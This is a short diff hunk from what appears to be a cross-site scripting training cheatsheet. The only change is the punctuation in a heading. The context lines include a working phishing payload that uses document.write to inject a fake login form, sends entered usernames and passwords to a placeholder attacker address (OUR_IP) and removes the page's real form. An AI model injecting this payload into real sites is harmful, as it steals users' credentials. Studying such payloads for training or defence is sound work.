@@ -49,7 +49,7 @@ Official module cheatsheet plus commands demonstrated across all sections:
 $("#todo").html('New Text');                                                           # jQuery equivalent for text replacement (requires jQuery already loaded on the page)
 ```
 
-### Phishing -- fake login form injection
+### Phishing - fake login form injection
 
 ```
 document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><input type="username" name="username" placeholder="Username"><input type="password" name="password" placeholder="Password"><input type="submit" name="submit" value="Login"></form>');document.getElementById('urlform').remove();
